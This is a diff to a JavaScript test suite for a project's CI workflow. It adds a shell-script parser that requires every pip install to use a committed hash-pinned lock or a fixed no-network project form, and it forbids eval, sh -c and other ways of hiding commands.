@@ -156,7 +156,7 @@ test('gate 1: schemas, asset pins, default-v1 without stop (the check is execute
 test('gate 2: Node 22 + 24, ignore-scripts install + single build, npm test with CI + INGUARD_PYTHON, TS smoke', () => {
   const job = jobs.typescript;
   assert.deepEqual(job.strategy.matrix.node.map(String), ['22', '24']);
-  for (const l of ['npm ci --ignore-scripts', 'npm run build', 'npm test', 'npm ci --prefix eval --ignore-scripts', 'npm --prefix eval run patch', 'bash scripts/smoke-install-ts.sh', ".venv/bin/python -m pip install -e '.[sidecar,dev]'", 'echo "INGUARD_PYTHON=$GITHUB_WORKSPACE/.venv/bin/python" >> "$GITHUB_ENV"']) {
+  for (const l of ['npm ci --ignore-scripts', 'npm run build', 'npm test', 'npm ci --prefix eval --ignore-scripts', 'npm --prefix eval run patch', 'bash scripts/smoke-install-ts.sh', ".venv/bin/python -m pip install --no-deps --no-index --no-build-isolation -e .", 'echo "INGUARD_PYTHON=$GITHUB_WORKSPACE/.venv/bin/python" >> "$GITHUB_ENV"']) {
     lit(job, l);
   }
   const l = linesOf(job);
@@ -166,15 +166,21 @@ test('gate 2: Node 22 + 24, ignore-scripts install + single build, npm test with
   assert.ok(!linesOf(job).some((x) => /INGUARD_SMOKE_SKIP_GIT/.test(x)), 'CI must not skip the git+file path');
 });
 
+/** Gate 3 keeps the CI-only Python smoke wired: a step that runs the script with the venv interpreter. */
+function assertSmokeWired(job) {
+  assertLine(linesOf(job), literal('bash scripts/smoke-install-py.sh'), 'bash scripts/smoke-install-py.sh');
+  const smoke = stepsOf(job).find((s) => s.run?.trim() === 'bash scripts/smoke-install-py.sh');
+  assert.ok(smoke, 'gate 3 must run scripts/smoke-install-py.sh in its own step');
+  assert.equal(smoke.env?.PYTHON, '${{ github.workspace }}/.venv/bin/python');
+}
+
 test('gate 3: Python 3.12 + 3.14, pytest, smoke builds sdist+wheel, unicode divergence (dump even on failure)', () => {
   const job = jobs.python;
   const versions = job.strategy.matrix.python.map(String);
   assert.ok(versions.includes('3.12') && versions.includes('3.14'));
-  lit(job, ".venv/bin/python -m pip install -e '.[sidecar,dev]'");
+  lit(job, ".venv/bin/python -m pip install --no-deps --no-index --no-build-isolation -e .");
   lit(job, '.venv/bin/python -m pytest -q');
-  lit(job, 'bash scripts/smoke-install-py.sh');
-  const smoke = stepsOf(job).find((s) => s.run?.trim() === 'bash scripts/smoke-install-py.sh');
-  assert.equal(smoke.env.PYTHON, '${{ github.workspace }}/.venv/bin/python');
+  assertSmokeWired(job);
   assert.ok(!linesOf(job).some((x) => /--outdir\s+"?\.?\/?dist\b/.test(x)), 'never build into ./dist');
 
   const u = jobs.unicode;
@@ -247,6 +253,8 @@ test('gate 4: dual-runtime lintRulePack steps pass on the real rules and fail on
   }
 });
 
+const PROJECT_FORM = '--no-deps --no-index --no-build-isolation';
+
 test('C-1: every venv gets the hash-pinned pip first; python -m build is --no-isolation', () => {
   const lock = fs.readFileSync(path.join(REPO, 'scripts', 'requirements-pip.lock'), 'utf8');
   assert.match(lock, /^pip==\d+\.\d+(\.\d+)? --hash=sha256:[0-9a-f]{64}$/m);
@@ -291,7 +299,7 @@ test('C-1: every venv gets the hash-pinned pip first; python -m build is --no-is
   const buildIdx = code.findIndex((l) => /-m build\b/.test(l));
   assert.ok(buildIdx > 0 && code[buildIdx].includes('--no-isolation'), 'smoke build must be --no-isolation');
   assert.ok(code.slice(0, buildIdx).some((l) => l.includes('--require-hashes --only-binary=:all: -r "$BUILD_LOCK"')), 'hash-locked build toolchain must precede the build');
-  assert.ok(!code.some((l) => /-m pip install/.test(l) && !l.includes('--require-hashes') && !/"\$target"/.test(l)), 'only the final target install may skip --require-hashes');
+  assert.ok(!code.some((l) => /-m pip install/.test(l) && !l.includes('--require-hashes') && !l.includes(PROJECT_FORM)), 'only the project install may skip --require-hashes (and then it is the project form)');
 });
 
 test('gate 5: parity on Python 3.12 and 3.14 against a live synthetic sidecar, latency telemetry asserted', () => {
@@ -328,18 +336,6 @@ test('gate 5: parity on Python 3.12 and 3.14 against a live synthetic sidecar, l
   const up = stepsOf(job).find((s) => s.uses?.startsWith('actions/upload-artifact@'));
   assert.equal(up.if, 'always()');
   assert.match(up.with.name, /\$\{\{ matrix\.python \}\}/, 'artifact names must be unique per matrix leg');
-});
-
-test('gate 6: npm audit (root + eval), pip-audit (installed env + both docker locks)', () => {
-  const job = jobs.advisories;
-  lit(job, 'npm audit --audit-level=high');
-  lit(job, 'npm audit --prefix eval --audit-level=high');
-  const r = linesOf(job).join('\n');
-  assert.match(r, /pip-audit" --path "\$SITE" --progress-spinner off/);
-  assert.match(r, /--disable-pip --no-deps --progress-spinner off \\\n-r docker\/requirements-sidecar\.lock/);
-  assert.match(r, /--disable-pip --no-deps --progress-spinner off \\\n-r docker\/requirements-build\.lock/);
-  assert.match(r, /pip install 'pip-audit==[0-9.]+'/);
-  assertLine(linesOf(job), /"\$RUNNER_TEMP\/sidecar-env\/bin\/python" -m pip install '\.\[sidecar\]'/);
 });
 
 test('gate 7: offline promptfoo in docker --network=none behind the deny proxy', () => {
@@ -392,6 +388,12 @@ test('gate 7: offline promptfoo in docker --network=none behind the deny proxy',
   assert.match(bsum.run, /GITHUB_STEP_SUMMARY/);
 });
 
+test('gate 8 installs the dev lock of Python 3.12, the project in the project form', () => {
+  const l = linesOf(jobs.container);
+  assertLine(l, /\.venv\/bin\/python -m pip install --require-hashes --only-binary=:all: -r ci\/locks\/dev-cp312\.lock/);
+  assertLine(l, literal('.venv/bin/python -m pip install --no-deps --no-index --no-build-isolation -e .'));
+});
+
 test('gate 8: sidecar container smoke with base-image digest note', () => {
   const job = jobs.container;
   lit(job, 'bash docker/test-sidecar-container.sh');
@@ -409,9 +411,748 @@ test('gate 8 script: the fixture is built from the synthetic package path (Task 
   assertLine(lines, /PYTHONPATH="\$REPO_ROOT\/python\/tests\/synthetic" "\$PY" - "\$WORK_DIR\/model" <<'PYEOF'/);
 });
 
+// ---- Task 002-25 (AC-1.2, AC-1.3, AC-1.6): every installer call reads a committed hash lock ------
+// Scripts (every step `run:` of ci.yml, and scripts/smoke-install-py.sh) are parsed the way bash reads
+// them, not as substrings: heredoc bodies end only on the exact terminator line (`<<`: the untrimmed
+// line; `<<-`: after leading tabs; `\TAG`, 'TAG', "TAG" and partly quoted delimiters are recognised),
+// whole-line comments are dropped, a trailing backslash joins the next line. Then:
+//  - a line that calls an installer (`-m pip`, `pip install|download|wheel`, `pipx`, `uv`/`uvx`,
+//    `ensurepip`, `get-pip`) must be exactly `<python> -m pip install --require-hashes --only-binary=:all:
+//    -r <lock>` with a committed lock that exists, or the project form `--no-deps --no-index
+//    --no-build-isolation` with `-e .`, `.` or `"$target"` after the venv's pip lock, env lock and
+//    `requirements-build.lock`; every other installer line, and any installer line inside a heredoc body, fails;
+//  - a script that holds an installer call may not use backslash continuations or a quote that stays open
+//    across lines (the parser would see a different command than bash), and no script may hide commands
+//    behind `eval` / `sh -c` (gate 7 `offline-eval` is the one allowlisted job);
+//  - installer words anywhere in the workflow outside a step `run:` (matrix values, job / workflow / step
+//    `env`, `with`), a `pip-version` key (an unhashed pip upgrade by setup-python), and a script line that
+//    starts with a `${{ }}` expression fail; `${{ matrix.lock }}` is accepted only as a path fragment of `-r`;
+//  - a comment satisfies nothing and a trailing comment makes the line an unrecognised form.
+const HASHED_HEAD = ['--require-hashes', '--only-binary=:all:', '-r'];
+const PROJECT_HEAD = PROJECT_FORM.split(' ');
+const PROJECT_TARGETS = ['-e .', '.', '"$target"'];
+const ALLOWED_LOCK = /^(?:scripts\/requirements-pip\.lock|docker\/requirements-[a-z0-9-]+\.lock|ci\/locks\/[a-z0-9-]+\.lock)$/;
+const PIP_LOCK_PATH = 'scripts/requirements-pip.lock';
+const BUILD_LOCK_PATH = 'docker/requirements-build.lock';
+const INSTALLER_RE = /-m\s+pip3?(?![\w-])|(?:^|[\s;&|('"`])pip3?\s+(?:install|download|wheel)\b|\bpipx\b|\buvx?\b|\bensurepip\b|\bget-pip\b|\beasy_install\b/;
+const INDIRECT_RE = /(?:^|[\s;&|('"`])eval\s+["'$(]|(?:^|[\s;&|('"`])(?:ba|z|da|k)?sh\s+-[cs]\b|\|\s*(?:\S*\/)?(?:ba|z|da|k)?sh(?:\s|$)|(?:^|[\s;&|(])source\s/;
+const lockExists = (rel) => fs.existsSync(path.join(REPO, rel));
+
+/** Delimiters of every `<<` / `<<-` heredoc opened on one command line. */
+function heredocDelims(line) {
+  const out = [];
+  for (const m of stripComment(line).matchAll(/(?<!<)<<(?!<)(-?)\s*((?:\$'[^']*'|\$"[^"]*"|[^\s<>|&;()'"\\$`]|\\.|'[^']*'|"[^"]*")+)/g)) {
+    out.push({ strip: m[1] === '-', tag: m[2].replace(/\$(?=['"])/g, '').replace(/\\(.)|'([^']*)'|"([^"]*)"/g, (_, a, b, c) => a ?? b ?? c) });
+  }
+  return out;
+}
+
+/** The line up to a comment (`#` at a word start outside quotes). */
+function stripComment(line) {
+  let q = null;
+  for (let k = 0; k < line.length; k += 1) {
+    const c = line[k];
+    if (q === null) {
+      if (c === '\\') k += 1;
+      else if (c === "'" || c === '"') q = c;
+      else if (c === '$' && line[k + 1] === "'") { q = 'a'; k += 1; }
+      else if (c === '#' && (k === 0 || /[\s;&|(]/.test(line[k - 1]))) return line.slice(0, k);
+    } else if (q === '"' || q === 'a') {
+      if (c === '\\') k += 1;
+      else if (c === (q === 'a' ? "'" : '"')) q = null;
+    } else if (c === "'") q = null;
+  }
+  return line;
+}
+
+/** Simple commands of one logical line as words with quotes and backslashes removed (`;`, `&`, `|` end a command). */
+function simpleCommands(line) {
+  const cmds = [];
+  let words = [];
+  let cur = '';
+  let has = false;
+  let q = null;
+  const endWord = () => { if (has) words.push(cur); cur = ''; has = false; };
+  const endCmd = () => { endWord(); if (words.length) cmds.push(words); words = []; };
+  for (let k = 0; k < line.length; k += 1) {
+    const c = line[k];
+    if (q === "'") { if (c === "'") q = null; else cur += c; continue; }
+    if (q === '"' || q === 'a') {
+      if (c === '\\') cur += line[(k += 1)] ?? '';
+      else if (c === (q === 'a' ? "'" : '"')) q = null;
+      else cur += c;
+      continue;
+    }
+    if (c === '\\') { cur += line[(k += 1)] ?? ''; has = true; }
+    else if (c === "'" || c === '"') { q = c; has = true; }
+    else if (c === '$' && line[k + 1] === "'") { q = 'a'; has = true; k += 1; }
+    else if (c === '#' && !has) break;
+    else if (/\s/.test(c)) endWord();
+    else if (c === ';' || c === '|' || c === '&') endCmd();
+    else { cur += c; has = true; }
+  }
+  endCmd();
+  return cmds;
+}
+const baseName = (w) => w.split('/').pop();
+/** Words of a command without leading assignments and transparent wrappers. */
+function commandWords(words) {
+  const w = [...words];
+  while (w.length > 0 && (/^[A-Za-z_]\w*=/.test(w[0]) || ['env', 'sudo', 'time', 'nohup', 'command', 'nice', '!', '(', '{'].includes(w[0]))) w.shift();
+  if (w.length > 0) w[0] = w[0].replace(/^[({]+/, '');
+  return w;
+}
+/** Does a simple command run pip (by script name or `-m pip`, any quoting), pipx, uv, ensurepip or get-pip? */
+function commandIsInstaller(words) {
+  const w = commandWords(words);
+  if (w.length === 0) return false;
+  if (/^(?:pip(?:3(?:\.\d+)?)?|pipx|uvx?|get-pip(?:\.py)?|easy_install)$/.test(baseName(w[0]))) return true;
+  return w.some((x, i) => (/^-[A-Za-z]*m$/.test(x) && /^(?:pip(?:3(?:\.\d+)?)?|pipx|ensurepip|uv)$/.test(baseName(w[i + 1] ?? ''))) || /^-[A-Za-z]*mpip(?:3(?:\.\d+)?)?$/.test(x));
+}
+const callsInstaller = (text) => INSTALLER_RE.test(text) || simpleCommands(text).some(commandIsInstaller);
+/** `-m venv` with anything but the destination (e.g. --upgrade-deps pulls an unhashed pip from PyPI). */
+function venvOptionProblems(text) {
+  const out = [];
+  for (const cmd of simpleCommands(text)) {
+    const w = commandWords(cmd);
+    const i = w.findIndex((x, j) => /^-[A-Za-z]*m$/.test(x) && w[j + 1] === 'venv');
+    if (i !== -1 && !(w.length === i + 3 && !w[i + 2].startsWith('-'))) out.push(`python -m venv with an option (only the destination is allowed): ${text}`);
+  }
+  return out;
+}
+const CONTROL_WORDS = new Set(['if', 'then', 'else', 'elif', 'fi', 'case', 'esac', 'while', 'until', 'for', 'do', 'done', 'select', 'function', 'exec', 'return', 'break', 'continue', '{', '}']);
+/** Control flow, function definitions and exec/return: a lock line inside dead code would still match a whole-line test. */
+function controlFlowProblems(texts) {
+  const out = [];
+  for (const t of texts) {
+    for (const cmd of simpleCommands(t)) {
+      const w = commandWords(cmd);
+      if (w.length > 0 && (CONTROL_WORDS.has(w[0]) || /\(\)$/.test(w[0]) || w[1] === '()')) out.push(`control flow or function definition in a step that holds a lock or installer line: ${t}`);
+    }
+  }
+  return out;
+}
+
+/** Physical lines of a script: `{ text (trimmed), raw, heredoc }`; comments and blank lines dropped. */
+function parseScript(script) {
+  const out = [];
+  const pending = [];
+  for (const raw of script.split('\n')) {
+    if (pending.length > 0) {
+      out.push({ text: raw.trim(), raw, heredoc: true });
+      const want = pending[0];
+      if ((want.strip ? raw.replace(/^\t+/, '') : raw) === want.tag) pending.shift();
+      continue;
+    }
+    const t = raw.trim();
+    if (t === '' || t.startsWith('#')) continue;
+    out.push({ text: t, raw, heredoc: false });
+    pending.push(...heredocDelims(t));
+  }
+  return { physical: out, unterminated: pending.length > 0 };
+}
+
+/** Joins trailing-backslash continuations of non-heredoc lines into logical lines. */
+function joinLogical(physical) {
+  const out = [];
+  let acc = null;
+  for (const l of physical) {
+    if (l.heredoc) {
+      out.push(l);
+      continue;
+    }
+    const piece = l.text.endsWith('\\') ? l.text.slice(0, -1).trimEnd() : l.text;
+    acc = acc === null ? piece : `${acc} ${piece}`;
+    if (!l.text.endsWith('\\')) {
+      out.push({ text: acc, raw: acc, heredoc: false });
+      acc = null;
+    }
+  }
+  if (acc !== null) out.push({ text: acc, raw: acc, heredoc: false });
+  return out;
+}
+
+/** Index of the first line after which a quote is still open, or -1. */
+function openQuoteLine(lines) {
+  let q = null;
+  for (const [i, l] of lines.entries()) {
+    for (let k = 0; k < l.length; k += 1) {
+      const c = l[k];
+      if (q === null) {
+        if (c === '\\') k += 1;
+        else if (c === '$' && l[k + 1] === "'") { q = 'a'; k += 1; }
+        else if (c === "'" || c === '"') q = c;
+        else if (c === '#' && (k === 0 || /\s/.test(l[k - 1]))) break;
+      } else if (q === '"' || q === 'a') {
+        if (c === '\\') k += 1;
+        else if (c === (q === 'a' ? "'" : '"')) q = null;
+      } else if (c === "'") q = null;
+    }
+    if (q !== null) return i;
+  }
+  return -1;
+}
+
+/** Parses one script and reports the constructs that make the line parser unreliable. */
+function guardScript(script, { allowIndirect = false, forbidControl = false } = {}) {
+  const { physical, unterminated } = parseScript(script);
+  const problems = [];
+  if (unterminated) problems.push('unterminated heredoc');
+  const code = physical.filter((l) => !l.heredoc);
+  const installer = physical.some((l) => callsInstaller(l.text));
+  const holdsLock = code.some((l) => /\.lock\b/.test(l.text));
+  if (installer) {
+    const cont = code.find((l) => l.text.endsWith('\\'));
+    if (cont) problems.push(`backslash continuation in a script that calls an installer: ${cont.text}`);
+  }
+  if (installer || holdsLock) {
+    if (openQuoteLine(code.map((l) => l.raw)) !== -1) problems.push('a quote stays open across lines in a script that holds a lock or installer line');
+    if (forbidControl) problems.push(...controlFlowProblems(joinLogical(code).map((l) => l.text)));
+  }
+  for (const l of code) problems.push(...venvOptionProblems(l.text));
+  if (!allowIndirect) {
+    const ind = code.find((l) => INDIRECT_RE.test(l.text));
+    if (ind) problems.push(`eval / sh -c / source hides commands: ${ind.text}`);
+  }
+  return { logical: joinLogical(physical), problems };
+}
+
+function pipProblems(marked, resolveLock) {
+  const problems = [];
+  const state = new Map(); // interpreter prefix -> which kinds of lock it has installed so far
+  for (const { text, heredoc } of marked) {
+    if (!heredoc && text.startsWith('${{')) problems.push(`a script line may not start with an expression: ${text}`);
+    if (!callsInstaller(text)) continue;
+    if (heredoc) {
+      problems.push(`installer call inside a heredoc: ${text}`);
+      continue;
+    }
+    const m = /^(\S+)\s+-m\s+pip3?\s+install\s+(.+)$/.exec(text);
+    if (!m) {
+      problems.push(`unrecognised installer line (one whole line, no trailing comment, only pip install): ${text}`);
+      continue;
+    }
+    const st = state.get(m[1]) ?? { pip: false, build: false, env: false };
+    state.set(m[1], st);
+    const tokens = m[2].replace(/\$\{\{\s*([^}]*?)\s*\}\}/g, '${{$1}}').split(/\s+/).filter((t) => t !== '--quiet' && t !== '--disable-pip-version-check');
+    if (tokens.length === 4 && HASHED_HEAD.every((h, i) => tokens[i] === h)) {
+      const paths = resolveLock(tokens[3]);
+      if (!paths || paths.length === 0) {
+        problems.push(`lock path does not resolve: ${text}`);
+        continue;
+      }
+      for (const p of paths) {
+        if (!ALLOWED_LOCK.test(p) || !lockExists(p)) problems.push(`not a committed lock (${p}): ${text}`);
+        if (p === PIP_LOCK_PATH) st.pip = true;
+        else {
+          if (!st.pip) problems.push(`install before ${PIP_LOCK_PATH} in ${m[1]}: ${text}`);
+          if (p === BUILD_LOCK_PATH) st.build = true;
+          else st.env = true;
+        }
+      }
+    } else if (PROJECT_HEAD.every((h, i) => tokens[i] === h) && PROJECT_TARGETS.includes(tokens.slice(PROJECT_HEAD.length).join(' '))) {
+      if (!(st.pip && st.env && st.build)) {
+        problems.push(`project install before its pip lock, env lock and ${BUILD_LOCK_PATH} in ${m[1]}: ${text}`);
+      }
+    } else {
+      problems.push(`pip install is neither hashed (${HASHED_HEAD.join(' ')} <lock>) nor the project form: ${text}`);
+    }
+  }
+  return problems;
+}
+
+/** `${{ matrix.lock }}` resolves over the `lock:` values of the job's matrix; any other expression does not resolve. */
+function ciResolver(job) {
+  const values = (job.strategy?.matrix?.include ?? []).map((i) => i.lock).filter((v) => typeof v === 'string');
+  return (tok) => {
+    const p = tok.replace(/^"|"$/g, '');
+    if (!p.includes('${{')) return [p];
+    if (!values.length) return null;
+    const out = values.map((v) => p.replaceAll('${{matrix.lock}}', v));
+    return out.some((x) => x.includes('${{')) ? null : out;
+  };
+}
+
+/** The smoke script names its locks as `NAME="$REPO_ROOT/<path>"`; `$PYTAG` ranges over cp312 and cp314. */
+function shellResolver(marked) {
+  const vars = new Map();
+  for (const { text: t, heredoc } of marked) {
+    const m = heredoc ? null : /^(?:[a-z0-9]+\)\s+)?([A-Z_]+)="\$REPO_ROOT\/([^"]+)"/.exec(t);
+    if (m) vars.set(m[1], [...(vars.get(m[1]) ?? []), m[2]]);
+  }
+  // every call site must pass a lock variable as its last argument; anything else resolves to nothing
+  const calls = marked.filter((c) => !c.heredoc && /^run_venv\s/.test(c.text)).map((c) => /^run_venv\s+\S+\s+"[^"]*"\s+\S+\s+"\$([A-Z_]+)"$/.exec(c.text)?.[1] ?? '?');
+  const expand = (rel) => (rel.includes('$PYTAG') ? ['cp312', 'cp314'].map((t) => rel.replaceAll('$PYTAG', t)) : [rel]);
+  return (tok) => {
+    const m = /^"\$([A-Za-z_]+)"$/.exec(tok);
+    if (!m) return null;
+    const names = m[1] === 'env_lock' ? calls : [m[1]];
+    if (names.length === 0 || names.some((n) => !vars.has(n))) return null;
+    return names.flatMap((n) => vars.get(n).flatMap(expand));
+  };
+}
+
+// Whole lines of the CI-only Python smoke that may not be deleted or reworded (the script is the evidence of M-1).
+const SMOKE_REQUIRED_LINES = [
+  'set -euo pipefail',
+  'REPO_ROOT="$(cd "$(dirname "${BASH_SOURCE[0]}")/.." && pwd -P)"',
+  'PY="$PYTHON"',
+  'PY="$INGUARD_PYTHON"',
+  'PY="$REPO_ROOT/.venv/bin/python"',
+  'PY=python3',
+  'WORK="$(mktemp -d "${TMPDIR:-/tmp}/inguard-smoke-py.XXXXXX")"',
+  'WORK="$(cd "$WORK" && pwd -P)"',
+  'export PIP_DISABLE_PIP_VERSION_CHECK=1',
+  'export PYTHONDONTWRITEBYTECODE=1',
+  'unset PYTHONPATH PYTHONHOME',
+  'trap cleanup EXIT',
+  "trap 'exit 130' INT",
+  "trap 'exit 143' TERM",
+  'PYTAG="$("$PY" -c \'import sys; print(f"cp{sys.version_info[0]}{sys.version_info[1]}")\')"',
+  'PIP_LOCK="$REPO_ROOT/scripts/requirements-pip.lock"',
+  'BUILD_LOCK="$REPO_ROOT/docker/requirements-build.lock"',
+  'CORE_LOCK="$REPO_ROOT/ci/locks/core-$PYTAG.lock"',
+  'cp312) SIDECAR_LOCK="$REPO_ROOT/docker/requirements-sidecar.lock" ;;',
+  'cp314) SIDECAR_LOCK="$REPO_ROOT/ci/locks/dev-cp314.lock" ;;',
+  'local label="$1" target="$2" mode="$3" env_lock="$4"',
+  '"$PY" -I "$REPO_ROOT/scripts/check_wheel_metadata.py" "$WHEEL" "$REPO_ROOT/pyproject.toml" || fail "wheel Requires-Dist differs from pyproject.toml"',
+  '"$PY" -m venv "$venv"',
+  '(cd "$cwd" && "$venv/bin/python" -I "$WORK/smoke.py" "$mode" "$REPO_ROOT") || fail "$label smoke failed"',
+  'run_venv wheel-base "$WHEEL" base "$CORE_LOCK"',
+  'run_venv wheel-sidecar "${WHEEL}[sidecar]" sidecar "$SIDECAR_LOCK"',
+  'run_venv sdist "$SDIST" base "$CORE_LOCK"',
+];
+const SMOKE_ASSIGN_RE = /(?:^|[\s;(])(?:local\s+|export\s+|declare\s+|readonly\s+)?(?:\w*(?:LOCK|lock)\w*|PYTAG|WHEEL|SDIST|target|REPO_ROOT|WORK|PY|PATH|PIP_\w+|PYTHON\w*|BASH_ENV|ENV)=/;
+// The functions of the script, whole bodies in order: a redefinition (`fail() { echo; }`, `run_venv() { :; }`) must not pass.
+const SMOKE_FUNCS = {
+  cleanup: ['cleanup() {', 'if [ "${INGUARD_SMOKE_KEEP:-}" = "1" ]; then', 'echo "smoke-install-py: keeping $WORK" >&2', 'else', 'rm -rf "$WORK"', 'fi', '}'],
+  log: ['log() { echo "[smoke-install-py] $*"; }'],
+  fail: ['fail() { echo "[smoke-install-py] FAIL: $*" >&2; exit 1; }'],
+  run_venv: [
+    'run_venv() {',
+    'local label="$1" target="$2" mode="$3" env_lock="$4"',
+    'local venv="$WORK/venv-$label"',
+    'log "$label: creating venv and installing $(basename "$target") from $(basename "$env_lock")"',
+    '"$PY" -m venv "$venv"',
+    '"$venv/bin/python" -m pip install --quiet --require-hashes --only-binary=:all: -r "$PIP_LOCK"',
+    '"$venv/bin/python" -m pip install --quiet --require-hashes --only-binary=:all: -r "$env_lock"',
+    '"$venv/bin/python" -m pip install --quiet --require-hashes --only-binary=:all: -r "$BUILD_LOCK"',
+    '"$venv/bin/python" -m pip install --quiet --no-deps --no-index --no-build-isolation "$target"',
+    'local cwd="$WORK/cwd-$label"',
+    'mkdir -p "$cwd"',
+    '(cd "$cwd" && "$venv/bin/python" -I "$WORK/smoke.py" "$mode" "$REPO_ROOT") || fail "$label smoke failed"',
+    'log "$label: OK"',
+    '}',
+  ],
+};
+const SMOKE_FORBIDDEN_WORDS = new Set(['exec', 'return', 'eval', 'source', '.', 'alias', 'enable', 'shopt', 'builtin', 'hash', 'break', 'continue']);
+const SMOKE_TOP_LEVEL = ['check_wheel_metadata.py', 'run_venv wheel-base', 'run_venv wheel-sidecar', 'run_venv sdist', 'set -euo pipefail'];
+
+/** Control-structure depth at the start of each logical line (if/case/for/while/until ... fi/esac/done, braces). */
+function smokeDepths(texts) {
+  let d = 0;
+  return texts.map((t) => {
+    const at = d;
+    for (const cmd of simpleCommands(t)) {
+      const w = commandWords(cmd);
+      if (w.length === 0) continue;
+      if (['if', 'case', 'for', 'while', 'until', 'select'].includes(w[0])) d += 1;
+      else if (['fi', 'esac', 'done'].includes(w[0])) d -= 1;
+      else if (w[0] === '}') d -= 1;
+      else if (/\(\)$/.test(w[0]) && w[1] === '{') d += 1;
+    }
+    return at;
+  });
+}
+
+function smokeProblems(sh) {
+  const g = guardScript(sh);
+  const code = g.logical.filter((l) => !l.heredoc);
+  const texts = code.map((l) => l.text);
+  const problems = [...g.problems, ...pipProblems(g.logical, shellResolver(g.logical))];
+  for (const line of SMOKE_REQUIRED_LINES) {
+    const n = texts.filter((t) => t === line).length;
+    if (n !== 1) problems.push(`required whole line must appear exactly once (${n}): ${line}`);
+  }
+  // functions: exactly the four known ones, each defined once with its whole body in order
+  const defs = texts.map((t, i) => [/^(?:function\s+)?([A-Za-z_]\w*)\s*\(\)/.exec(t)?.[1], i]).filter(([n]) => n !== undefined);
+  for (const [name, body] of Object.entries(SMOKE_FUNCS)) {
+    const at = defs.filter(([n]) => n === name);
+    if (at.length !== 1) problems.push(`function ${name} must be defined exactly once (${at.length})`);
+    else if (texts.slice(at[0][1], at[0][1] + body.length).join('\n') !== body.join('\n')) problems.push(`function ${name} differs from the pinned body`);
+  }
+  for (const [n] of defs) if (!(n in SMOKE_FUNCS)) problems.push(`unknown function definition: ${n}`);
+  // the evidence lines run at top level, never inside if/case/for/while or a function
+  const depths = smokeDepths(texts);
+  texts.forEach((t, i) => {
+    if (SMOKE_TOP_LEVEL.some((k) => t.includes(k)) && depths[i] !== 0 && !t.startsWith('set ')) problems.push(`evidence line inside control flow (depth ${depths[i]}): ${t}`);
+  });
+  for (const t of texts) {
+    for (const cmd of simpleCommands(t)) {
+      const w = commandWords(cmd);
+      if (w.length === 0) continue;
+      if (SMOKE_FORBIDDEN_WORDS.has(w[0])) problems.push(`forbidden command ${w[0]}: ${t}`);
+      if (['set', 'trap', 'unset', 'export'].includes(w[0]) && !SMOKE_REQUIRED_LINES.includes(t)) problems.push(`${w[0]} outside the pinned lines: ${t}`);
+    }
+    for (const m of t.matchAll(/\|\|\s*(\S+)/g)) {
+      if (m[1] !== 'fail' && !(m[1].startsWith('true') && t.startsWith('WHEEL_SCHEMA_COUNT='))) problems.push(`|| must be followed by fail: ${t}`);
+    }
+  }
+  for (const t of texts) {
+    if (SMOKE_ASSIGN_RE.test(t) && !SMOKE_REQUIRED_LINES.includes(t) && !/^(?:WHEEL|SDIST)="\$\(find "\$DIST" /.test(t)) {
+      problems.push(`assignment to a lock, target or tag variable outside the pinned lines: ${t}`);
+    }
+    const bare = t.replace(/\s#.*$/, '');
+    if (/\bCI\b|GITHUB_\w+|RUNNER_\w+/.test(bare)) problems.push(`a skip decision keyed on CI: ${t}`);
+    if (/^\[.*\]\s*&&/.test(bare)) problems.push(`a conditional && command (a skip decision): ${t}`);
+    if (/\bexit\b(?!\s+[1-9]\d*\b)/.test(bare)) problems.push(`exit without a non-zero literal status: ${t}`);
+    // `grep -c` exits 1 on zero matches; this one line is the only allowed `|| true` (its count is asserted next).
+    if (!bare.startsWith('WHEEL_SCHEMA_COUNT=') && /\|\|\s*(true|:)\b|\bset \+e\b/.test(bare)) problems.push(`swallowed failure: ${t}`);
+  }
+  const iMeta = texts.indexOf(SMOKE_REQUIRED_LINES.find((l) => l.includes('check_wheel_metadata')));
+  const iRun = texts.indexOf(SMOKE_REQUIRED_LINES.find((l) => l.startsWith('run_venv wheel-base')));
+  if (iMeta === -1 || iRun === -1 || iMeta > iRun) problems.push('the metadata check must run before the first run_venv');
+  return problems;
+}
+
+/** `${{ }}` in a script: `matrix.lock` only inside a `-r ci/locks/...` path, `matrix.python` / `matrix.node` only inside a word. */
+function exprProblems(line) {
+  const out = [];
+  for (const m of line.matchAll(/\$\{\{\s*([^}]*?)\s*\}\}/g)) {
+    const before = line[m.index - 1] ?? ' ';
+    const after = line[m.index + m[0].length] ?? ' ';
+    const embedded = !/\s/.test(before) || !/\s/.test(after);
+    const ok = m[1] === 'matrix.lock'
+      ? /-r ci\/locks\/[^\s]*\$\{\{\s*matrix\.lock\s*\}\}[^\s]*\.lock$/.test(line)
+      : /^matrix\.(?:python|node)$/.test(m[1]) && embedded;
+    if (!ok) out.push(`expression ${m[0]} is not allowed in this position of a script line: ${line}`);
+  }
+  return out;
+}
+
+/** Whole-workflow guard: installer words only in step `run:` scripts, no pip-version, scripts parsed with guardScript. */
+function ciProblems(yamlText) {
+  const doc = YAML.parse(yamlText);
+  const problems = [];
+  const walk = (node, trail) => {
+    if (typeof node === 'string') {
+      const isRun = trail.at(-1) === 'run' && trail.at(-3) === 'steps';
+      const isName = trail.at(-1) === 'name'; // step / job names are labels, never executed
+      if (!isRun && !isName && node.split('\n').some((x) => callsInstaller(x))) problems.push(`installer word outside a step run script (${trail.join('.')}): ${node.slice(0, 80)}`);
+    } else if (node && typeof node === 'object') {
+      for (const [k, v] of Object.entries(node)) {
+        if (k === 'pip-version') problems.push(`pip-version input (an unhashed pip upgrade): ${trail.join('.')}`);
+        walk(v, [...trail, k]);
+      }
+    }
+  };
+  walk(doc, []);
+  for (const [name, job] of Object.entries(doc.jobs)) {
+    const lines = [];
+    for (const step of stepsOf(job)) {
+      if (typeof step.run !== 'string') continue;
+      const g = guardScript(step.run, { allowIndirect: name === 'offline-eval', forbidControl: true });
+      for (const l of g.logical.filter((x) => !x.heredoc)) problems.push(...exprProblems(l.text).map((p) => `${name}: ${p}`));
+      problems.push(...g.problems.map((p) => `${name}: ${p}`));
+      lines.push(...g.logical);
+    }
+    problems.push(...pipProblems(lines, ciResolver(job)).map((p) => `${name}: ${p}`));
+  }
+  return problems;
+}
+const jobLogicalMarked = (job) => stepsOf(job).flatMap((st) => (typeof st.run === 'string' ? joinLogical(parseScript(st.run).physical) : []));
+/** Logical (continuation-joined, comment-free) command lines of every step script of a job. */
+const logicalOf = (job) => stepsOf(job).flatMap((s) => (typeof s.run === 'string' ? joinLogical(parseScript(s.run).physical) : [])).filter((l) => !l.heredoc).map((l) => l.text);
+const SMOKE_SH = fs.readFileSync(path.join(REPO, 'scripts', 'smoke-install-py.sh'), 'utf8');
